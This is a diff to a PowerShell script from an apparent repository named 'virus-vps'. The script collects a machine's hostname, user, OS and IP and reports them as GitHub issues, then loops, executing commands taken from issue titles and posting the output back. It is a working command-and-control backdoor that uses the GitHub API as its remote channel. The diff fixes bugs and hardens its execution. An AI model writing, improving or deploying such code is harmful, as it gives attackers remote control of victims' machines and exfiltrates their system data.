@@ -4,6 +4,7 @@ $OWNER = "phkong2134-sudo"
 $REPO = "virus-vps"
 $API = "https://api.github.com/repos/$OWNER/$REPO"
 $TOKEN = "[REDACTED]"
+$headers = @{ Authorization = "token $TOKEN"; "Content-Type" = "application/json" }
 
 # Quick popup notification
 Add-Type -AssemblyName System.Windows.Forms
@@ -27,7 +28,6 @@ $body = "HOSTNAME=$hostname`nUSER=$username`nOS=$os`nIP=$ip`nTIME=$time`nSTATUS=
 
 # Report to GitHub
 try {
-    $headers = @{ Authorization = "token $TOKEN"; "Content-Type" = "application/json" }
     $payload = @{ title = "REPORT: $hostname"; body = $body } | ConvertTo-Json
     Invoke-RestMethod -Uri "$API/issues" -Method POST -Headers $headers -Body $payload
     Write-Host "Report sent to GitHub"
@@ -41,12 +41,12 @@ Write-Host "Entering command loop..."
 while ($true) {
     try {
         $issues = Invoke-RestMethod -Uri "$API/issues?labels=command&state=open&per_page=1" -Headers $headers
-        if ($issues.Count -gt 0) {
+        if ($issues -and $issues.Count -gt 0) {
             $cmd = $issues[0].title -replace "^CMD: ", ""
             Write-Host "Executing: $cmd"
             
             # Execute command and capture output
-            $output = & powershell -Command $cmd 2>&1 | Out-String
+            $output = & powershell -NoProfile -Command $cmd 2>&1 | Out-String
             
             # Send output back to GitHub
             $outputPayload = @{ title = "CMD-OUTPUT: $cmd"; body = $output } | ConvertTo-Json
